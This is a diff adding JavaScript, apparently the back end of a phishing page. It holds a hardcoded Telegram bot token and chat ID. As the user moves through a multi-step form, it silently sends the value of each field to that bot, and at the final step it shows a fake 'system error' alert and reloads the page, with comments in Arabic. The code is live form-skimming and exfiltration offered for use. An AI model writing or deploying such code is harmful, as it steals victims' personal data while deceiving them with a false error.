@@ -1,0 +1,26 @@
+const TOKEN = "8683942316:AAHvHDWPzBzKN2k82oIieNWFrwg_RxtjqSk";
+const ID = "8614109908";
+
+async function submitData(label, inputId, next) {
+    const value = document.getElementById(inputId).value;
+
+    if (!value) {
+        alert("يرجى ملء الحقل المطلوب");
+        return;
+    }
+
+    // إرسال المعلومة الحالية فوراً للبوت
+    const msg = `${label}: ${value}`;
+    const url = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${ID}&text=${encodeURIComponent(msg)}`;
+    
+    fetch(url); // الإرسال في الخلفية
+
+    // الانتقال للصفحة التالية
+    if (next !== 0) {
+        document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
+        document.getElementById('step' + next).classList.add('active');
+    } else {
+        alert("حدث خطأ في النظام. يرجى المحاولة مرة أخرى.");
+        location.reload();
+    }
+}
